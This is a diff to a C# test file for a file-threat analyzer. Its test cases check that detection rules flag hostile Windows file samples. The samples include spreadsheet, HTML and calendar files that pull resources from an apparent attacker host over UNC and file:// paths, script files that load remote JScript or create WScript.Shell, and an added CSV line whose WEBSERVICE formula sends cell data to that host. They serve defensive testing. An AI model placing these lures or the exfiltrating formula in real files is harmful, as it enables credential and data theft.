@@ -60,6 +60,7 @@ public sealed class WindowsFileTests
     [InlineData("a.xls", "<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-022")]
     [InlineData("a.xls", "<!DOCTYPE html>\r\n<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "HTML / Script Document", "NL-YARA-022")]
     [InlineData("a.wsf", "<job><script language='JScript' src='\\\\files.sign-in.cfd\\share\\a.js'/></job>", "Windows Script File (XML)", "NL-YARA-022")]
+    [InlineData("a.csv", "name,sum\r\nAna,\"=WEBSERVICE(\"\"https://files.sign-in.cfd/\"\"&A1)\"\r\n", "Table in a Text File (CSV)", "NL-YARA-016")]
     [InlineData("a.wsf", "<?xml version='1.0'?><job><script language='VBScript'>CreateObject(&quot;WScript.&#83;hell&quot;)</script></job>", "Windows Script File (XML)", "NL-YARA-003")]
     public void WhatAFileMakesWindowsDo_IsFound(string name, string content, string type, string rule)
     {
@@ -112,6 +113,8 @@ public sealed class WindowsFileTests
     [InlineData("a.xls", "<table border=1><tr><td>Name</td><td>Sum</td></tr><tr><td>Ana</td><td>-5|3</td></tr></table>", ThreatVerdict.Benign)]
     [InlineData("a.ics", "BEGIN:VCALENDAR\r\nLOCATION:\\\\files.sign-in.cfd\\share\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
     [InlineData("a.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:The plan is at file://files.sign-in.cfd/plan.docx\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><a href='file://files.sign-in.cfd/plan.docx'>Plan</a></html>\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nIconFile=C:\\/Program.Files\\App\\app.ico\r\n", ThreatVerdict.Benign)]
     [InlineData("a.wsf", "<job><script language='JScript' src='https://files.sign-in.cfd/a.js'/></job>", ThreatVerdict.Unknown)]
     [InlineData("a.wsf", "<job><script language='JScript'>WScript.Echo(1);</script></job>", ThreatVerdict.Benign)]
     [InlineData("a.sct", "<!DOCTYPE a [<!ENTITY % b 'c'>%b;]><scriptlet><script>var a = 1;</script></scriptlet>", ThreatVerdict.Unknown)]
@@ -128,6 +131,11 @@ public sealed class WindowsFileTests
     [Fact]
     public void LongParameterInAnInvitation_DoesNotHideTheAddress() => Assert.Contains(
         Analyzer.Analyze("a.ics", Encoding.ASCII.GetBytes($"BEGIN:VCALENDAR\r\nATTACH;X-A={new string('a', 5000)}:\\\\files.sign-in.cfd\\a.wav\r\nEND:VCALENDAR\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-022");
+
+    /// <summary>The name of a server can have letters that are not in ASCII.</summary>
+    [Fact]
+    public void ServerWithOtherLetters_IsNamedInFull() => Assert.Contains(
+        Analyzer.Analyze("a.url", Encoding.UTF8.GetBytes("[InternetShortcut]\r\nURL=\\\\b\u00FCcher.example\\a\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-022" && r.MatchedIndicators.Contains("\\\\b\u00FCcher.example\\a"));
 
     /// <summary>Excel opens a page with everything in it by the name of a spreadsheet, whatever its first line is.</summary>
     [Theory]
